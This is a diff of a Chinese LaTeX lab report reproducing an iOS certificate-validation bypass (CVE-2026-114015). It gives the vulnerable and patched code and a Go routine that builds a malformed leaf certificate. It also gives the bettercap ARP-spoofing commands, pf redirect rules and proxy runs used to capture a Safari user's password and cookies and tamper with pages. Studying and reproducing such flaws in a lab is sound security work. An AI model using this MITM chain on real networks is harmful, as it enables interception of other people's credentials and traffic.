@@ -1,134 +1,218 @@
+% !TeX root = main.tex
 \section*{摘要}\addcontentsline{toc}{section}{摘要}
 
-本实验在运行 iOS 26.6 的 iPhone 上复现了证书验证漏洞 CVE-2026-114015。由于 Apple 的 libboringssl 和 Security.framework 在处理证书链时存在差异，系统在验证服务器身份时可能使用不同的证书。攻击者利用这一缺陷，无需安装 CA 就能对 HTTPS 流量实施中间人攻击。实验中，使用同一 Wi-Fi 下的 Mac、bettercap ARP 欺骗和 pf 重定向，捕获了 iPhone 使用 Safari 浏览网站时的请求头、明文登录密码和会话 Cookie，并将页面替换为攻击者内容。漏洞源于 Apple TLS 栈的证书处理流程，证书验证被绕过后，即使目标地址是 HTTPS，相关连接的机密性和完整性也已经无法保证。
+\begingroup\kaishu
+CVE-2026-114015 是 Apple 系统中的证书验证漏洞，
+由系统证书链解析缺陷引起，导致两个关键验证组件实际验证的并非同一张叶子证书。
+处于特权网络位置的攻击者可以借此构造伪造证书插入真实证书链首位，在不安装 CA 证书的情况下实施中间人攻击。
+本实验在运行 iOS 26.6 的 iPhone 上对此漏洞进行了复现，
+在同一 Wi-Fi 网络下通过 ARP 欺骗和流量重定向，
+对 iPhone 使用 Safari 访问网站的过程实施中间人攻击，
+成功捕获了请求头、明文登录密码和会话 Cookie，并将页面替换为攻击者内容。
+实验结果表明，运行未修复版本 iOS 的 iPhone 确实接受了伪造证书链并建立 TLS 连接，
+证实该漏洞在真实设备环境下被成功复现。\par
+\endgroup
 
-\textbf{关键词}　CVE-2026-114015；iOS；证书链验证；TLS；HTTPS
+\textbf{关键词}　CVE-2026-114015；证书验证绕过；中间人攻击；iOS
 
-\section{漏洞背景}
+\section{漏洞分析}
 
-\subsection{漏洞信息}
+\subsection{漏洞概述}
 
-CVE-2026-114015 是 Apple 产品中的证书验证问题，Apple 于 2026 年 12 月 21 日发布安全更新[1]。该漏洞出现在 Apple 系统处理服务器证书的过程中。libboringssl 在将证书链转换为系统安全框架（Security.framework）能够识别的格式时存在缺陷，导致两个组件可能使用不同的证书进行验证。Apple 公告称，处在特权网络位置的攻击者可能借此拦截网络流量，BoringSSL 项目组进一步指出，问题出在 Apple 将 BoringSSL 接入系统的方式，其他使用 BoringSSL 的项目不受这一漏洞影响[5]。
+CVE-2026-114015 是 Apple 系统在验证服务器证书时存在的漏洞。
+Apple 于 2026 年 12 月 21 日发布安全更新修复了此漏洞，
+并在公告中指出，
+处于特权网络位置的攻击者可能利用该漏洞拦截网络流量\cite{apple27}。
+表~\ref{tab:cve-overview} 汇总了该漏洞的基本信息。
 
-\begin{center}
-\small\setstretch{1.15}
-\begin{tabularx}{\linewidth}{lX}
+\begin{table}[H]
+\centering
+\caption{CVE-2026-114015 漏洞基本信息}
+\label{tab:cve-overview}
+\small\setstretch{1.35}
+\begin{tabularx}{\linewidth}{@{}lX@{}}
 \toprule
-项目 & 内容 \\
+{\reportSong\bfseries 项目} & {\reportSong\bfseries 说明} \\
 \midrule
 CVE 编号 & CVE-2026-114015 \\
-涉及组件 & Apple 的 libboringssl 与系统安全框架 Security.framework \\
-漏洞类型 & 证书验证不当（CWE-295）[6] \\
-严重性 & CVSS 3.1 评分 8.1（High）[6] \\
-已修复版本（部分） & iOS 和 iPadOS 的 27.3.1、18.7.13 版本[1][6] \\
-实验设备 & iPhone 17，iOS 26.6 \\
+漏洞类型 & 证书验证不当（CWE-295）\cite{ghsa} \\
+涉及组件 & Apple 的 libboringssl 与 Security.framework\cite{esser} \\
+影响范围 & iOS、
+    iPadOS、
+    macOS、
+    watchOS、
+    tvOS、
+    visionOS 等系统的部分版本\cite{ghsa} \\
+严重程度 & 高危（CVSS v3.1 基础评分 8.1 分）\cite{ghsa} \\
+首次报告者 & Substrate\cite{apple27} \\
+首次公开披露日期 & 2026 年 12 月 21 日\cite{cve114015} \\
+安全更新发布日期 & 2026 年 12 月 21 日\cite{apple27,apple18} \\
 \bottomrule
 \end{tabularx}
-\end{center}
+\end{table}
 
-\subsection{对 HTTPS 通信的影响}
+此漏洞具有较高的安全风险，
+直接破坏了 HTTPS 对服务器身份的认证。
+如果处于特权网络位置的攻击者利用此漏洞，被攻击方的浏览器可能与冒充目标网站的中间人建立加密连接。
+攻击者作为中间人可以读取浏览器提交的敏感数据，也可以替换服务端返回的页面。
+在被攻击方的视角下，浏览器地址栏中的域名正确且仍显示使用了 HTTPS 加密连接，
+但通信内容的机密性与完整性已无法得到保证。
 
-浏览器访问 HTTPS 网站时，需要确认两件事。第一，通信对方持有与证书中公钥对应的私钥。第二，这张证书可信，且适用于正在访问的域名。如果系统分别用两张不同的证书完成这两项检查，即使两项检查都通过，也无法确认通信对方就是目标网站。
+\subsection{漏洞成因}
 
-在这种情况下，浏览器可能与中间代理建立加密连接。代理作为连接的一端，可以读取浏览器提交的内容，也可以决定浏览器收到什么页面。因此，即使地址栏显示正确的域名，用户提交的数据仍可能泄露，看到的页面也可能已被替换。
+当前互联网上的加密通信普遍依赖 TLS 协议实现加密传输，
+但仅建立加密通道并不足以防止冒充，客户端还必须核验服务端身份\cite{tls13,identity}。
+这一核验通常依托服务端下发的证书链完成，其中位于首位的叶子证书用于声明服务器的身份\cite{tls13}。
+客户端需要确认该证书可信且与目标域名匹配，同时验证对方持有该证书公钥对应的私钥\cite{tls13,identity}。
 
-\section{漏洞成因}
+在 iOS 中，上述两项核验由两个组件来完成。
+其中，\texttt{libboringssl} 负责核实私钥持有证明，即使用叶子证书中的公钥验证 TLS 握手签名；
+\texttt{Security.framework} 负责核实证书身份与信任链，
+检查证书是否在有效期内、是否与访问的域名匹配，以及能否追溯到受信任的根证书。
+自然地，这两项检查必须针对同一张叶子证书，否则握手签名所对应的公钥便无法与受信任的目标网站身份对应。
 
-\subsection{系统如何验证服务器身份}
+由于这两个组件接受的数据格式不同，在 \texttt{libboringssl} 完成握手签名验证后，
+其收到的证书数据需转换为 \texttt{Security.framework} 可处理的证书对象，
+以供后续的身份与信任链核验。
+然而，在受影响版本的实现中，Apple 各平台在证书链交接环节均存在缺陷。
+相关的缺陷代码示意如下\cite{esser}：
 
-服务器发送的证书链中，第一张证书称为叶子证书，用于标识服务器。在 Apple 的实现中，libboringssl 从这张证书中提取公钥，用它验证 TLS 握手签名。Security.framework 则检查证书是否在有效期内、是否与访问的域名匹配，以及证书链能否追溯到受信任的根证书。两项验证必须针对同一张叶子证书。
-
-\subsection{两项验证为何使用了不同的证书}
-
-有公开研究比较了 iOS 27.3 和 iOS 27.3.1 中的 libboringssl，发现问题出在两个组件交接证书链的环节[3][4]。libboringssl 需要把收到的证书数据转换成 Security.framework 能够处理的证书对象。下面用一段简化的 C 代码表示修复前的转换过程：
-
-\begin{lstlisting}[language=C]
-for (size_t i = 0; i < certificate_count; i++) {
-    SecCertificateRef cert = SecCertificateCreateWithBytes(
-        kCFAllocatorDefault, certificate_data[i], certificate_len[i]);
-
+\begin{lstlisting}[language=C,basicstyle=\linespread{1}\fontsize{8.5bp}{12bp}\selectfont\codeFont\color{codeInk}]
+for (size_t i = 0; i < sk_CRYPTO_BUFFER_num(buffers); i++) {
+    CRYPTO_BUFFER *buffer = sk_CRYPTO_BUFFER_value(buffers, i);
+    SecCertificateRef cert = SecCertificateCreateWithBytes(kCFAllocatorDefault,
+        CRYPTO_BUFFER_data(buffer), CRYPTO_BUFFER_len(buffer));
     if (cert == NULL) {
-        log_error("failed to parse certificate %zu", i);
+        os_log_error(log, "Failed to extract certificate #%zu", i);
         continue;
     }
-
     CFArrayAppendValue(certificates, cert);
     CFRelease(cert);
 }
 \end{lstlisting}
 
-这段代码逐张解析证书，解析失败的证书会被跳过，循环继续处理下一张。若解析失败的是第一张证书（\texttt{i == 0}），最终列表就会从原来的第二张证书开始。
+这段循环体现了交接环节的具体缺陷。
+其中，\texttt{buffers} 对应 \texttt{libboringssl} 侧保存的原始证书数据，
+代码逐项调用 \texttt{SecCertificateCreateWithBytes} 将其转换为 \texttt{Security.framework} 可处理的 \texttt{SecCertificateRef}，
+再追加至 \texttt{certificates} 供后续核验。
+然而，当某张证书解析失败（\texttt{cert == NULL}）时，
+代码仅记录日志便执行 \texttt{continue} 跳过该证书，继续处理后续证书，
+并未中止转换或拒绝该连接。
 
-此时，libboringssl 已经使用第一张证书中的公钥完成了握手签名验证；Security.framework 随后验证的却是第二张证书及其证书链。两项检查都通过，但针对的不是同一张叶子证书。
+若解析失败的恰好是位于首位的叶子证书（即\texttt{i == 0}时），
+该证书会被直接丢弃，
+\texttt{certificates} 中被添加的首个证书就错误地变成了原证书链中的第二张证书，
+后续 \texttt{Security.framework} 的核验也将基于第二张证书进行。
+此时，握手签名验证仍针对第一张证书的公钥，
+而后续的身份与信任链核验却使用了第二张证书。
+即便两项检查全部通过，他们所针对的证书已经不一致，
+公钥与目标网站身份之间的对应关系被破坏，对于证书链的验证也就失去了意义。
+处于特权网络位置（如路由器、运营商、VPN 服务提供商）的攻击者可以利用这一缺陷，
+劫持连接并替换下发的证书链，借此实施中间人攻击。
 
-\Needspace{10cm}
-\subsection{修复后的处理方式}
 
-根据公开的补丁分析[3]，修复后的处理增加了对第一张证书的判断：
+\subsection{漏洞修复}
 
-\begin{lstlisting}[language=C]
-if (cert == NULL) {
-    if (i == 0) {
-        CFRelease(certificates);
-        return NULL;
-    }
+Apple 已在多个操作系统的安全更新中修复此漏洞\cite{ghsa}。
 
-    log_error("failed to parse certificate %zu", i);
-    continue;
-}
+修复后，系统在处理证书链时对首张叶子证书解析失败的情况单独处理，修复补丁差异如下\cite{esser}：
+
+\begin{lstlisting}[style=reportPatch]
+ for (size_t i = 0; i < sk_CRYPTO_BUFFER_num(buffers); i++) {
+     CRYPTO_BUFFER *buffer = sk_CRYPTO_BUFFER_value(buffers, i);
+     SecCertificateRef cert = SecCertificateCreateWithBytes(kCFAllocatorDefault,
+         CRYPTO_BUFFER_data(buffer), CRYPTO_BUFFER_len(buffer));
+     if (cert == NULL) {
++        if (i == 0) {
++            os_log_error(log, "Failed to extract certificate #%zu", (size_t)0);
++            CFRelease(certificates);
++            return NULL;
++        }
+         os_log_error(log, "Failed to extract certificate #%zu", i);
+         continue;
+     }
+     CFArrayAppendValue(certificates, cert);
+     CFRelease(cert);
+ }
 \end{lstlisting}
 
-当第一张证书无法解析时，转换直接返回失败，TLS 握手也随之终止；后面的证书不能替代第一张证书。对于其他位置解析失败的证书，程序仍采用跳过并继续处理的方式。
+其中，当 \texttt{i == 0} 的证书无法解析时，
+证书交接流程直接释放已构建的 \texttt{certificates} 并返回 \texttt{NULL}，
+TLS 握手随之终止，避免了使用不完整的证书链进行后续验证。
 
-\section{实验环境与场景}
+\newpage
+\section{漏洞复现实验设计}
 
-\subsection{设备与工具}
+\subsection{实验目的与环境}
 
-\begin{center}
-\small\setstretch{1.15}
-\begin{tabularx}{\linewidth}{lp{.31\linewidth}X}
+本实验旨在验证 iOS 设备能否正确识别异常证书链，
+并评估证书验证结果对 HTTPS 通信机密性和完整性的影响。
+
+实验环境与所用工具如表~\ref{tab:environment}~所示。
+
+\begin{table}[H]
+\centering
+\caption{实验环境与工具}
+\label{tab:environment}
+\small\setstretch{1.35}
+\begin{tabularx}{.85\linewidth}{@{}p{.24\linewidth}X@{}}
 \toprule
-角色 & 设备与系统 & 配置说明 \\
+{\reportSong\bfseries 项目} & {\reportSong\bfseries 具体配置} \\
 \midrule
-实验代理主机 & MacBook Air，macOS 15.6.1 & 运行代理并保存日志，macOS 的修复信息见文献[2] \\
-测试客户端 & iPhone 17，iOS 26.6 & 使用 Safari，未配置 Wi-Fi 代理 \\
-实验网络 & 同一 Wi-Fi 局域网 & 本次测试记录的是 IPv4 通信 \\
-软件工具 & Go、bettercap、pf、sqlite3、curl & 对照测试中的 curl 使用 OpenSSL 3.0.15 \\
+测试客户端 & iPhone 17（iOS 26.6） \\
+中间人主机 & MacBook Air（macOS 15.6.1） \\
+网络环境 & 两台设备接入同一 Wi-Fi 局域网 \\
+测试站点 & \testSite{} \\
+软件工具 & \texttt{Xavier-kvxyz/cve-2026-114015}\cite{xavier}、\newline
+    \texttt{bettercap}、
+    \texttt{pf}、
+    \texttt{sqlite3}、
+    \texttt{curl} \\
 \bottomrule
 \end{tabularx}
-\end{center}
+\end{table}
 
-\shot{fig1}{实验主机的 macOS 版本、IPv4 地址和默认网关}
-
-\shot{fig2}{PoC 的 main.go 行数、编译结果和命令行参数}
+在本实验中，
+iPhone 是被测客户端，
+MacBook Air 上运行的漏洞复现程序对 iPhone 发起的 HTTPS 请求实施中间人攻击，
+在其与测试网站之间充当中间人。
+\figref{fig3} 展示了手机的系统版本和 Wi-Fi 设置。
 
 \begin{figure}[H]
   \centering
   \begin{subfigure}[c]{.35\linewidth}\includegraphics[width=\linewidth]{img/fig3a.png}\caption{iOS 26.6}\end{subfigure}
   \hspace{.07\linewidth}
-  \begin{subfigure}[c]{.32\linewidth}\includegraphics[width=\linewidth]{img/fig3b.png}\caption{IPv4 地址与代理状态}\end{subfigure}
-  \caption{实验手机设置}
+  \begin{subfigure}[c]{.32\linewidth}\includegraphics[width=\linewidth]{img/fig3b.png}\caption{IPv4 地址与 Wi-Fi 设置}\end{subfigure}
+  \caption{实验手机设置}\label{fig:fig3}
 \end{figure}
 
-\subsection{测试站点}
+测试期间，
+iPhone 未配置 Wi-Fi 代理，
+也未安装自定义 CA 证书或描述文件。
+这些条件能够排除用户侧信任配置对验证结果的干扰，确保观察到的是系统行为。
 
-本实验采用 ARP 欺骗改变目标设备的网络通信路径。由于 IPv6 使用邻居发现协议（NDP）进行地址解析，不受 ARP 欺骗的影响，因此当目标设备通过 IPv6 访问网站时，相关流量可能不会经过实验代理。因此，本实验仅在 IPv4 网络环境下进行。
+实验选用公开测试站点 \testSite{} 的登录流程作为目标场景。
+该过程兼顾客户端向服务端提交凭证的上行请求与服务端返回页面的下行响应，
+便于在同一实验条件下分别评估通信机密性与完整性所受的影响。
 
-测试站点使用 demo.guru99.com。该站点提供公开登录页，并且只有 IPv4 记录、没有 IPv6 记录；站点仍会通过 IPv4 访问，因而能被当前 PoC 的 IPv4 ARP/pf 拦截链捕获。
+\subsection{漏洞验证程序分析}
 
-\subsection{实验前提与范围}
+本实验使用的验证程序来自 \texttt{Xavier-kvxyz/cve-2026-114015}\cite{xavier}，
+以 Go 实现并在 MacBook Air 上运行。
 
-攻击者与受害者连接同一 Wi-Fi，能够在攻击机上发起 ARP 欺骗，并把该网段的 IPv4 TCP/443 流量重定向到本地代理。受害设备是运行未修复 iOS 的 iPhone，使用 Safari 访问 HTTPS 站点；它没有配置 Wi-Fi 代理，也没有安装自定义 CA 或描述文件。整个过程中，测试登录只使用站点的公开测试账号 tutorial / tutorial。
+要绕过客户端的证书校验，中间人必须同时面对两个矛盾的需求：
+一方面需要用自己生成的私钥完成握手签名，
+另一方面又要避免因证书链不被信任而被客户端拒绝。
+为此，程序将由自签名证书裁剪出的畸形证书放在证书链首位，
+使握手签名阶段使用第一张畸形证书对应的公钥，
+而在交接时触发漏洞，使得这张证书因解析失败被跳过，
+导致后续核验改用后面的缓存证书链，
+从而让客户端放行连接。
 
-\section{PoC 分析}
-
-实验使用的概念验证程序（PoC）是一个用 Go 编写的 HTTPS 代理，共 950 行[7][8]。程序不直接读取手机内部的证书状态，它在真实网络通信中充当中间人，观察 iPhone 是否会接受一条特殊构造的证书链。它主要完成三件事：构造一张用于握手的异常证书，把这张证书放到真实网站证书链的最前面，并在握手成功后读取和转发请求。
-
-\subsection{构造异常证书}
-
-程序运行时先生成一对密钥和一张自签名证书。自签名证书不会被系统信任；为了测试系统的两项验证是否会使用不同的证书，程序在攻击模式下调用 \texttt{malformedLeaf}，把这张证书的外层内容删掉一部分。
-
-\texttt{malformedLeaf} 的核心逻辑如下（省略了部分完整性检查）：
+为此，程序先生成密钥对与自签名证书，
+再调用 \texttt{malformedLeaf} 对原始 DER 编码证书实施结构破坏，
+以触发第~1.2~节所述的缺陷条件，促使客户端在交接阶段调用 \texttt{SecCertificateCreateWithBytes} 处理索引为~0~的叶子证书时返回 \texttt{NULL}，进而跳过该证书并使后续核验时使用原证书链中的第二张证书。
+该函数的具体实现如下：
 
 \begin{lstlisting}[language=Go]
 func malformedLeaf(certDER []byte) ([]byte, error) {
@@ -149,14 +233,22 @@ func malformedLeaf(certDER []byte) ([]byte, error) {
 }
 \end{lstlisting}
 
-正常证书由主体、签名算法和签名值等部分组成。这个函数只保留包含公钥的主体，把外层的签名算法和签名值去掉。剩余内容仍足以让 libboringssl 取出公钥，因此 TLS 握手签名可以使用攻击者的私钥完成；但 Security.framework 在完整解析证书时会发现结构不完整，无法把它当成有效证书。
+标准的 X.509 证书在 DER 编码下是一个外层序列，
+依次由待签名证书体、签名算法标识和签名值三部分组成。
+上述代码先通过两次 \texttt{asn1.Unmarshal} 逐层剥离外层封装，
+取出包含公钥的证书体字节流 \texttt{tbs.FullBytes}，
+随后舍弃签名算法标识与签名值，
+再以 \texttt{0x30} 序列标签和长度字段 \texttt{derLength} 重新封装。
+这样得到的字节序列仍带有公钥信息，
+足以支撑后续握手签名，
+但由于缺少完整的签名封装，
+客户端调用 \texttt{SecCertificateCreateWithBytes} 解析时会返回 \texttt{NULL}，
+从而触发跳过逻辑。
 
-这段代码体现了漏洞利用的关键：同一张残缺证书在 libboringssl 和 Security.framework 中得到了不同的处理结果。
-
-\Needspace{10cm}
-\subsection{把异常证书放到真实证书链前面}
-
-在透明代理模式下，手机发往目标网站的连接会经过代理。代理先从 TLS 握手中读取目标域名，再从该网站取得真实证书链，并把攻击者的异常证书放在最前面：
+构造畸形证书后，程序需要把它拼接至真实证书链中下发，
+从而在客户端侧制造握手签名与证书链核验的不一致。
+程序随后通过以下逻辑拼接证书链，
+并将证书链与私钥返回给握手流程：
 
 \begin{lstlisting}[language=Go]
 chain, err := cache.get(host, "443")
@@ -170,190 +262,352 @@ return &tls.Certificate{
 }, nil
 \end{lstlisting}
 
-发给 iPhone 的证书链因而是：
+代码先读取目标域名在~443~端口缓存的证书链，
+再把前文由 \texttt{malformedLeaf} 生成的畸形证书放在最前面，
+随后拼接缓存的证书链，
+最后连同私钥一起发给客户端完成握手。
+一旦客户端跳过第一张畸形证书，
+后续核验就会直接针对缓存中的证书链进行，
+从而误把中间人当作目标网站并放行连接。
 
-\begin{enumerate}
-  \item 攻击者的异常叶子证书；
-  \item 真实网站的叶子证书；
-  \item 真实网站的中间证书。
-\end{enumerate}
+此处的 TLS 握手发生在客户端与中间人之间，
+而不是客户端与目标网站之间。
+握手成功后，
+客户端发来的内容会先被中间人解密并记录，
+再由中间人另起连接重新加密转发给目标网站；
+网站返回的内容同样会先经过中间人读取或替换，
+再加密发回客户端，
+从而实现中间人窃听与篡改。
 
-libboringssl 会用第一张证书中的公钥验证握手签名。如果 iPhone 接受这条链，手机与代理之间的 TLS 连接就会建立，后面的 HTTP 请求也会被代理读取。
+\subsection{实验方案}
 
-\subsection{从日志和数据库判断结果}
+本实验以 iPhone 上的 Safari 为测试对象，
+以 MacBook Air 为中间人主机，
+考察 Safari 在中间人攻击场景下对异常证书链的处理。
 
-握手成功后，程序中的 \texttt{handleForwardTLS} 会读取手机发出的 HTTP 请求，向真实网站发起另一条请求，再把响应返回手机。启用 \texttt{-forward} 时，请求和响应内容保存到 SQLite 的 \texttt{requests} 表，请求头保存到 \texttt{headers} 表。
-
-因此，PoC 通过以下记录判断实验结果：
+实验围绕以下三个维度评估漏洞利用的实际效果：
 
 \begin{itemize}
-  \item 代理日志是否出现握手成功；
-  \item 数据库中是否出现手机刚提交的请求、请求头和响应；
-  \item 页面显示的内容来自真实网站还是代理预设页面。
+  \item \textbf{身份认证}：中间人能否冒充目标网站与客户端建立 TLS 连接。
+  \item \textbf{机密性}：中间人能否监听到客户端提交的敏感信息。
+  \item \textbf{完整性}：中间人能否篡改服务器返回的信息。
 \end{itemize}
 
-如果手机拒绝证书，握手无法完成，后面也不会出现对应的 HTTP 请求。实验中能够在数据库里读到登录表单中的密码和 Cookie，说明代理已经完成 TLS 握手并解密了 HTTP 内容。
+此外，本文还设置了两组对照实验：
+(1)在相同设备与浏览器下对比异常证书链与普通自签名证书，
+确认系统不会普遍放行不受信任的证书；
+(2)以基于 OpenSSL 3.0.15 的 \texttt{curl} 作为对照，
+比较两种客户端对同一异常证书链的处理结果。
 
-\subsection{对照模式与白名单}
+\subsection{实验过程}
 
-\texttt{-control} 模式使用一张完整、可解析的自签名证书。它会正常走完解析流程，但因为不是可信证书，预期会被 iPhone 拒绝。通过比较两种证书的握手结果，可以判断 iPhone 是否也会接受普通的自签名证书。
+\figref{flow} 展示了复现实验的整体流程。
 
-握手失败时，程序把客户端和域名加入白名单，后续连接直接转发。因此，页面之后能够打开，并不说明之前的证书被接受。
+\begin{figure}[H]
+  \centering
+  \begin{tikzpicture}[
+    font=\reportHei\zihao{5},
+    flow/.style={-{Stealth[length=1.6mm]},semithick,draw=codeBlue},
+    box/.style={rounded corners=2pt,draw=codeMuted,fill=codePaper,
+      inner sep=1pt,minimum height=.86cm,minimum width=2.28cm}]
+    \node[box,minimum width=1.86cm] (arp) at (.93,0) {ARP 欺骗};
+    \node[box,minimum width=2.18cm] (mitm) at (3.43,0) {中间人攻击};
+    \draw[flow] (arp) -- (mitm);
 
-另外，代理从真实网站获取证书链和转发请求时没有验证上游证书。因此，这部分程序只能证明客户端与代理之间的握手和内容读取情况，不能说明代理连接的一定是真实网站。
+    % Safari 实验的三个步骤共用标题，各自下方标出验证维度。
+    \draw[rounded corners=2pt,draw=codeBlue!65,fill=codeBlue!4]
+      (5,-1.32) rectangle (12.92,1.32);
+    \draw[flow] (mitm) -- (5,0);
+    \node[font=\reportLatin\reportHei\bfseries\small,text=codeBlue]
+      at (8.96,1) {Safari 实验};
+    \foreach \x/\num/\action/\aspect in {
+      6.26/1/访问测试网站/身份认证,
+      8.96/2/监听敏感信息/通信机密性,
+      11.66/3/篡改返回内容/通信完整性}{
+      \node[circle,fill=codeBlue,text=white,inner sep=0pt,minimum size=4.6mm,
+        font=\reportLatin\bfseries\zihao{5}] (step\num) at (\x,.37) {\num};
+      \node at (\x,-.25) {\action};
+      \node[text=codeBlue,font=\zihao{-5}] at (\x,-.89) {\aspect};
+    }
+    \draw[flow,shorten <=2mm,shorten >=2mm] (step1) -- (step2);
+    \draw[flow,shorten <=2mm,shorten >=2mm] (step2) -- (step3);
 
-\section{连接测试与结果}
+    \node[box] (cert) at (14.72,.66) {证书对照};
+    \node[box] (client) at (14.72,-.66) {客户端对照};
+    \draw[semithick,codeBlue] (12.92,0) -- (13.21,0);
+    \draw[flow] (13.21,0) |- (cert.west);
+    \draw[flow] (13.21,0) |- (client.west);
+  \end{tikzpicture}
+  \caption{实验流程}
+  \label{fig:flow}
+\end{figure}
 
-\subsection{curl 对异常证书链的处理}
+将 iPhone 和 MacBook Air 接入同一 Wi-Fi 网络。
+实验期间，
+iPhone 保持原有的网络与证书信任设置。
+在 MacBook Air 上使用 \texttt{bettercap} 进行 ARP 欺骗实验。
 
-为比较不同客户端对同一条证书链的处理，实验先用基于 OpenSSL 3.0.15 的 curl 访问主实验网站。图 4 和图 5 分别记录了代理的启动状态和客户端的报错信息。
-
-\shot{fig4}{curl 对照测试中的代理启动记录}
-
-\shot{fig5}{curl 在解析证书时报告字段缺失}
-
-curl 已通过代理建立 CONNECT 隧道，但随后在 TLS 握手阶段报告了以下错误。
-
-\begin{lstlisting}[style=reportLog]
-OpenSSL/3.0.15: error:06800079:asn1 encoding routines::field missing
+\begin{lstlisting}[language=bash]
+net.probe off
+net.show
+set arp.spoof.targets 192.168.0.110
+set arp.spoof.fullduplex true
+set arp.spoof.forwarding true
+arp.spoof on
 \end{lstlisting}
 
-\texttt{field missing} 表示解析证书时发现必需字段缺失。此次连接在证书解析阶段中止，curl 未能完成 TLS 握手。
+中间人实验使用 macOS 的 \texttt{pf} 管理流量重定向，
+实验范围限定为测试手机的 IPv4 通信。
 
-\subsection{实验网络与连接状态}
+\begin{lstlisting}[language={}]
+cat > /tmp/cve-pf-direct.conf <<'EOF'
+rdr pass on en0 inet proto tcp from 192.168.0.110 to any port 443 -> 127.0.0.1 port 8463
+block drop in quick on en0 inet proto udp from 192.168.0.110 to any port 443
+pass in all
+pass out all
+EOF
+sudo sysctl -w net.inet.ip.forwarding=1
+sudo sysctl -w net.inet.ip.redirect=0
+sudo pfctl -f /tmp/cve-pf-direct.conf
+sudo pfctl -E
+sudo pfctl -sn
+sudo pfctl -sr | head -20
+\end{lstlisting}
 
-图 6 显示 Mac 上的代理已开始监听连接。此时尚不能判断手机的请求是否经过代理。
+Safari 实验期间，
+由 MacBook Air 上的漏洞验证程序记录 TLS 握手过程，
+并将请求和响应保存至 SQLite 数据库。
 
-\shot{fig6}{透明转发代理启动成功，监听 127.0.0.1:8463}
+\begin{lstlisting}[language=bash]
+rm -f /tmp/cve.sqlite /tmp/cve-whitelist.txt /tmp/cve-proxy.log
+./cve-mitm -addr 127.0.0.1:8463 -transparent -forward \
+  -db /tmp/cve.sqlite \
+  -whitelist /tmp/cve-whitelist.txt \
+  2>&1 | tee /tmp/cve-proxy.log
+\end{lstlisting}
 
-图 7 和图 8 记录了局域网中的设备及实验期间的网络状态。测试手机的局域网地址为 \texttt{192.168.0.110}。
+在 iPhone 上打开 Safari 无痕浏览标签页，
+访问 \testSite{} 的登录页，
+记录浏览器是否显示证书警告。
+待页面加载完成后，
+使用站点提供的公开测试账号提交登录表单。
+随后使用 \texttt{sqlite3} 按域名筛选最近 10 条请求，
+记录请求时间、请求方法、访问路径和响应状态码。
 
-\shot{fig7}{bettercap 对 192.168.0.0/24 网段的主机发现结果，其中 192.168.0.110 为目标 iPhone}
+\begin{lstlisting}[language=SQL]
+sqlite3 -header -column /tmp/cve.sqlite \\
+  "SELECT id, ts, client_ip, host, method, uri, status
+   FROM requests WHERE host='demo.guru99.com'
+   ORDER BY id DESC LIMIT 10;"
+\end{lstlisting}
 
-\shot{fig8}{bettercap 启动双向 ARP 欺骗}
+登录实验结束后，
+重新启动漏洞验证程序，
+以程序内置的页面作为替代内容\cite{xavier}，对登录页面进行篡改。
+在同一台 iPhone 上用 Safari 再次访问登录页，
+对比两次访问时地址栏显示的域名和页面正文。
+
+\begin{lstlisting}[language=bash]
+rm -f /tmp/cve-tamper.log
+./cve-mitm -addr 127.0.0.1:8463 -transparent \\
+  2>&1 | tee /tmp/cve-tamper.log
+\end{lstlisting}
+
+证书对照实验沿用同一台 iPhone 和 Safari，
+将异常叶子证书换为结构完整但不受信任的自签名证书，
+比较两次连接的 TLS 握手记录。
+
+\begin{lstlisting}[language=bash]
+rm -f /tmp/cve-whitelist-control.txt
+./cve-mitm -addr 127.0.0.1:8463 -transparent -control \\
+  -whitelist /tmp/cve-whitelist-control.txt \\
+  2>&1 | tee /tmp/cve-proxy-control.log
+\end{lstlisting}
+
+客户端对照实验使用基于 OpenSSL 3.0.15 的 \texttt{curl} 访问同一测试站点，
+记录证书解析和 TLS 握手过程，
+与 Safari 处理同一异常证书链时的记录进行比较。
+
+\begin{lstlisting}[language=bash]
+curl -v -x http://127.0.0.1:8463 \\
+  https://demo.guru99.com/test/newtours/login.php || true
+\end{lstlisting}
+
+\newpage
+\section{实验结果与分析}
+
+\subsection{服务器身份认证}
+
+在运行 iOS 26.6 的 iPhone 17 上，
+Safari 成功加载了测试站点的登录页（\figref{fig12}）。
+页面顶部的提示与 Safari 的隐私功能有关，
+访问期间未出现证书警告。
+
+\shot[.403]{fig12}{Safari 成功加载测试站点的登录页}
+
+\shot{fig11}{测试站点的 TLS 握手记录与 HTTP 响应状态码}[
+  \logboxes{2122}{628}{454/56/695/84,988/224/1215/252}]
+
+\figref{fig11} 显示，
+中间人与手机完成了 TLS 1.3 握手，
+随后在同一连接上收到了发往测试站点的 HTTP 请求。
+结合 Safari 正常加载登录页的表现，
+可以判断 Safari 接受了中间人提供的异常证书链。
+
+\clearpage
+\subsection{通信机密性}
+
+使用站点提供的公开测试账号提交登录表单后，
+Safari 显示登录成功（\figref{fig15}）。
+
+\shot[.342]{fig15}{Safari 显示测试账号登录成功}
+
+\figref{fig16} 中的 POST 请求体包含用户名和密码字段，
+两者的取值均与手机端提交的内容一致。
+这表明中间人能够读取登录表单中的信息。
+
+\shot{fig16}{测试账号登录时的表单提交记录}[
+  \logboxes{2112}{324}{29/288/1042/316}]
+
+除登录表单外，
+中间人还记录了页面加载期间的资源请求。
+\figref{fig13} 列出了部分请求的时间、路径和响应状态码。
+
+\shot{fig13}{Safari 加载登录页时发出的资源请求}[
+  \logboxes{1868}{498}{1569/151/1675/490}]
 
 \clearpage
 \setlength{\intextsep}{6pt}
-图 9 记录了 macOS 数据包过滤器（pf）的运行状态。
+\figref{fig14} 展示了其中三条请求的请求头。
+来源页面（\texttt{Referer}）指向本次访问的登录页，
+请求头中还包含浏览器标识（\texttt{User-Agent}）和 \texttt{Cookie}。
 
-\shot[.27]{fig9}{直接加载的 pf 重定向规则与启用状态}
+\shot{fig14}{登录页加载期间的 HTTP 请求头}[
+  \logboxes{2088}{908}{386/316/1363/344}]
 
-实验初期，部分连接停留在 \texttt{CLOSED:SYN\_SENT} 状态，未能完成 TCP 连接。调整网卡校验和设置后，连接恢复。由于故障发生在 TLS 握手之前，这段记录不用于判断证书验证是否通过。
+登录页的响应通过 \texttt{Set-Cookie} 下发了会话标识（\figref{fig17}）。
+提交登录表单后，
+浏览器在后续资源请求中仍携带相同的标识（\figref{fig18}）。
 
-\subsection{iPhone 的握手结果与页面加载}
+\shot{fig17}{登录页响应中下发的会话标识}[
+  \logboxes{2074}{594}{162/314/360/342}]
 
